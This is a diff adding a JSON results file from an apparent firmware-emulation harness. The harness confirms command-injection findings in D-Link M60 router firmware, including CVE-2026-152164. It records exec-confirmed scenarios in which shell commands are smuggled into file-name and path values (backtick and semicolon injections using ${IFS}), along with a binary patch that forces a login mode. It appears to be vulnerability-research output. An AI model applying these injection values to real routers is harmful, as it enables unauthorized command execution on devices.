@@ -1,0 +1,70 @@
+{
+  "schema": "mango-m60-live-scenarios/1",
+  "target": "D-Link M60 A1 1.20.B02",
+  "binary_sha256": "a9062879a448dc756ca6319ef6f1432e0b41c83dd693fce4ef369c1f1ad69f9d",
+  "harness_note": "sub_3EE50 mode patch and pre-login uid session are harness-assisted; this is not a stock exploit proof.",
+  "all_passed": true,
+  "scenarios": {
+    "cve-2026-152164": {
+      "scenario": "cve-2026-152164-flupl-restore",
+      "cve": "CVE-2026-152164",
+      "status": "exec-confirmed",
+      "marker_hit": true,
+      "marker": "/home/vboxuser/m60-rootfs-extract/x",
+      "passed": true,
+      "http": [
+        "HTTP/1.1 202 Accepted"
+      ],
+      "value": "`touch${IFS}x`.bin",
+      "function": "sub_34C90",
+      "harness": [
+        {
+          "kind": "m60_mode_patch",
+          "harness_assisted": true,
+          "guest_base": "0x5500000000",
+          "address": "0x3ee50",
+          "before_hex": "fd7bb9a941d03bd5",
+          "after_hex": "00088052c0035fd6",
+          "purpose": "force WirelessRouter(64) so DHMAPI Login runs"
+        }
+      ],
+      "auth": {
+        "kind": "dhmapi_login_request_cookie_uid",
+        "cookie_len": 24,
+        "harness_assisted": true
+      },
+      "binary_sha256": "a9062879a448dc756ca6319ef6f1432e0b41c83dd693fce4ef369c1f1ad69f9d",
+      "target": "D-Link M60 A1 1.20.B02"
+    },
+    "sub_367A0": {
+      "scenario": "sub_367A0-flupl-self-fpath",
+      "function": "sub_367A0",
+      "status": "exec-confirmed",
+      "marker_hit": true,
+      "marker": "/home/vboxuser/m60-rootfs-extract/m60_self_pwn",
+      "passed": true,
+      "http": [
+        "HTTP/1.1 303 See Other"
+      ],
+      "value": "x;touch${IFS}m60_self_pwn",
+      "harness": [
+        {
+          "kind": "m60_mode_patch",
+          "harness_assisted": true,
+          "guest_base": "0x5500000000",
+          "address": "0x3ee50",
+          "before_hex": "fd7bb9a941d03bd5",
+          "after_hex": "00088052c0035fd6",
+          "purpose": "force WirelessRouter(64) so DHMAPI Login runs"
+        }
+      ],
+      "auth": {
+        "kind": "dhmapi_login_request_cookie_uid",
+        "cookie_len": 24,
+        "harness_assisted": true
+      },
+      "binary_sha256": "a9062879a448dc756ca6319ef6f1432e0b41c83dd693fce4ef369c1f1ad69f9d",
+      "target": "D-Link M60 A1 1.20.B02"
+    }
+  }
+}
